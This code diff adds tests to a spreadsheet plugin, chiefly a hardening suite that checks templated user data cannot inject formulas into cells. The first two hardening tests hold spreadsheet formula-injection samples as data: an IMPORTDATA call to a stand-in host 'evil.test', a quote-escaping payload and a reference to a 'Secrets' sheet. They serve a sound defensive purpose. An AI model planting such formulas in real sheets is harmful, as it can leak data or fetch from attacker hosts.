@@ -6,7 +6,7 @@ import { defaultLimits } from "../../types.ts";
 import { createPluginFiles } from "../context.ts";
 import type { InstallValues, PluginHttpRequest } from "../contract.ts";
 import { nodeOf } from "../registry.ts";
-import { columnIndexOf, columnLetterOf, spreadsheetRefOf } from "./sheet.ts";
+import { columnIndexOf, columnLetterOf, firstRowOf, spreadsheetRefOf } from "./sheet.ts";
 
 type Reply = Partial<HttpResponseOutput>;
 
@@ -79,6 +79,7 @@ async function runAction(
   config: Record<string, JsonValue>,
   route: Route,
   source: Record<string, JsonValue> = {},
+  values: Record<string, JsonValue> = {},
 ) {
   const definition = nodeOf(type);
   if (!definition?.run) throw new Error(`${type} is not registered.`);
@@ -95,6 +96,7 @@ async function runAction(
   };
   const result = await definition.run({
     node: { config: source },
+    evaluate: async (expression: string) => values[expression] ?? null,
     config: definition.config.parse(config),
     installed: installedValues(),
     http,
@@ -290,6 +292,7 @@ describe("sheets plugin", () => {
         { spreadsheetId, columns, cellFormat },
         sheetRoute([table[0]!]),
         source,
+        { "trigger.body.count": 2 },
       );
       return { output, json: writesOf(requests)[0]!.json };
     };
@@ -581,5 +584,118 @@ describe("sheets plugin", () => {
         ),
       ),
     ).rejects.toThrow("Those cells are protected");
+  });
+});
+
+describe("sheets hardening", () => {
+  async function appendedCells(
+    source: Record<string, JsonValue>,
+    resolved: Record<string, JsonValue>,
+    values: Record<string, JsonValue>,
+  ) {
+    const { requests } = await runAction(
+      "sheets.append_row",
+      { spreadsheetId, ...resolved },
+      sheetRoute([table[0]!]),
+      source,
+      values,
+    );
+    return (writesOf(requests)[0]!.json as { values: JsonValue[][] }).values[0];
+  }
+
+  test("data put into an author's formula cannot add one of its own", async () => {
+    const phone = 'IMPORTDATA("https://evil.test")';
+    const columns = (name: string, email: string, status: string) => ({
+      columns: [
+        { key: "Name", value: name },
+        { key: "Email", value: email },
+        { key: "Status", value: status },
+      ],
+    });
+    expect(
+      await appendedCells(
+        columns("+{{ phone }}", "=A2*{{ qty }}", '=HYPERLINK("{{ url }}")'),
+        columns(`+${phone}`, "=A2*3", '=HYPERLINK("https://ok.test")'),
+        { phone, qty: 3, url: "https://ok.test" },
+      ),
+    ).toEqual([`'+${phone}`, "=A2*3", '=HYPERLINK("https://ok.test")']);
+    const escape = '")&IMPORTDATA("x';
+    expect(
+      await appendedCells(
+        columns('=HYPERLINK("{{ url }}")', "={{ cell }}", "{{ formula }}"),
+        columns(`=HYPERLINK("${escape}")`, "=Secrets!A1", "=1"),
+        { url: escape, cell: "Secrets!A1", formula: "=1" },
+      ),
+    ).toEqual([`'=HYPERLINK("${escape}")`, "'=Secrets!A1", "'=1"]);
+  });
+
+  test("templated formulas in JSON follow the same rule", async () => {
+    const source = '{ "Name": "=A2*{{ qty }}", "Email": "=\\"a\\"&{{ bad }}" }';
+    const data = JSON.stringify({ Name: "=A2*3", Email: '="a"&NOW()' });
+    expect(
+      await appendedCells({ data: source }, { mapping: "json", data }, { qty: 3, bad: "NOW()" }),
+    ).toEqual(["=A2*3", `'="a"&NOW()`, ""]);
+  });
+
+  test("append starts at the table when column A is empty", async () => {
+    const { requests } = await runAction(
+      "sheets.append_row",
+      { spreadsheetId, columns: [{ key: "Name", value: "Ada" }] },
+      (request, url): Reply => {
+        if (isMetadata(url)) return { body: metadata };
+        if (isValuesRead(request, url)) {
+          return rangeOf(request).endsWith("!A:A")
+            ? { body: {} }
+            : { body: { values: [["", "Name"]] } };
+        }
+        return { body: {} };
+      },
+    );
+    const write = writesOf(requests)[0]!;
+    expect(rangeOf(write)).toBe("'Sheet1'!B1:B1:append");
+    expect(write.json).toMatchObject({ values: [["Ada"]] });
+  });
+
+  test("a number shown with separators still matches its stored value", async () => {
+    const { output } = await runAction(
+      "sheets.append_or_update_row",
+      { spreadsheetId, matchColumn: "Id", columns: [{ key: "Id", value: "1000" }] },
+      (request, url): Reply => {
+        if (isMetadata(url)) return { body: metadata };
+        if (isValuesRead(request, url)) {
+          const stored = url.searchParams.get("valueRenderOption") === "UNFORMATTED_VALUE";
+          return { body: { values: [["Id"], [stored ? 1000 : "1,000"]] } };
+        }
+        return { body: {} };
+      },
+    );
+    expect(output).toMatchObject({ updated: 1, appended: 0 });
+  });
+
+  test("reads the appended row from a tab whose name has an exclamation mark", () => {
+    expect(firstRowOf("'Hi!B2'!A7:C7")).toBe(7);
+  });
+
+  test("a column called rowNumber is kept beside the row number", async () => {
+    const rows = [
+      ["rowNumber", "Name"],
+      ["A-7", "Ada"],
+    ];
+    const read = await runAction("sheets.get_rows", { spreadsheetId }, sheetRoute(rows));
+    expect(read.output.rows).toEqual([{ rowNumber_column: "A-7", Name: "Ada", rowNumber: 2 }]);
+    const written = await runAction(
+      "sheets.update_row",
+      {
+        spreadsheetId,
+        matchBy: "rowNumber",
+        mapping: "json",
+        data: [{ rowNumber: 2, Name: "Grace" }],
+      },
+      sheetRoute(rows, () => ({ body: {} })),
+    );
+    expect(writesOf(written.requests)[0]!.json).toMatchObject({
+      data: [{ range: "'Sheet1'!B2", values: [["Grace"]] }],
+    });
+    expect(written.output.rows).toEqual([{ rowNumber_column: "A-7", Name: "Grace", rowNumber: 2 }]);
   });
 });
